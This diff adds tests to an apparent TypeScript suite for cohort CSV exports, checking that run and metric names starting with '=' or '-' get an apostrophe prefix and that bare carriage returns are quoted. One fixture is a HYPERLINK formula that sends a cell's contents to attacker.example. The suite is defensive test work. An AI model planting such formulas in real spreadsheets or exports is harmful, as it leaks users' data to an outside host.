@@ -705,6 +705,51 @@ describe('cohortBundleLongCsv', () => {
   });
 });
 
+describe('cohort CSVs with spreadsheet-hostile names', () => {
+  const formulaName = '=HYPERLINK("https://attacker.example/?d="&A3,"Open")';
+  const [seriesA, seriesB] = TITER_PANEL.series;
+  const hostile = {
+    ...TITER_PANEL,
+    name: '-x',
+    series: [
+      {
+        ...seriesA,
+        seriesName: formulaName,
+        runName: formulaName,
+        samples: [{ ...seriesA.samples[0], value: -5 }],
+      },
+      { ...seriesB, seriesName: 'Batch\rB', runName: 'Batch\rB' },
+    ],
+  } satisfies CohortPanel;
+  const formulaCell = `'=HYPERLINK(""https://attacker.example/?d=""&A3,""Open"")`;
+
+  it('prefixes formula-leading run names and quotes a bare CR in the panel CSV', () => {
+    const rows = cohortPanelCsv(hostile, 'inoculation').split('\n');
+    expect(rows[1]).toBe(
+      `coordinate_group,t_hours_from_inoculation,occurrence_at_time,"${formulaCell} (g/L) · ${TITER_A_ID}",` +
+        `${TITER_A_ID} — quality,${TITER_A_ID} — observation origin,"Batch\rB (g/L) · ${TITER_B_ID}",` +
+        `${TITER_B_ID} — quality,${TITER_B_ID} — observation origin`
+    );
+    expect(rows[2]).toBe(
+      `anchor_relative:inoculation,0,1,-5,good,${originCell(originA0)},3,good,${originCell(originB0)}`
+    );
+  });
+
+  it('prefixes a formula-leading metric name and quotes a bare CR in the bundle CSV', () => {
+    expect(cohortBundleCsv([hostile], 'inoculation').split('\n')[1]).toBe(
+      `coordinate_group,t_hours_from_inoculation,occurrence_at_time,"'-x (g/L) — ${formulaName.replaceAll('"', '""')} · ${TITER_A_ID}",` +
+        `${TITER_A_ID} — quality,${TITER_A_ID} — observation origin,"'-x (g/L) — Batch\rB · ${TITER_B_ID}",` +
+        `${TITER_B_ID} — quality,${TITER_B_ID} — observation origin`
+    );
+  });
+
+  it('prefixes run and metric names but not a negative value in the long CSV', () => {
+    const rows = cohortBundleLongCsv([hostile], 'inoculation').split('\n');
+    expect(rows[1].startsWith(`${RUN_A_ID},"${formulaCell}",titer,'-x,g/L,0,-5,good,`)).toBe(true);
+    expect(rows[2].startsWith(`${RUN_B_ID},"Batch\rB",titer,'-x,g/L,0,3,good,`)).toBe(true);
+  });
+});
+
 it('records the displayed revision map and fingerprint in comparison exports and links', async () => {
   const { comparisonShareUrl, parseComparisonSnapshot } = await import(
     '../lib/comparison-provenance'
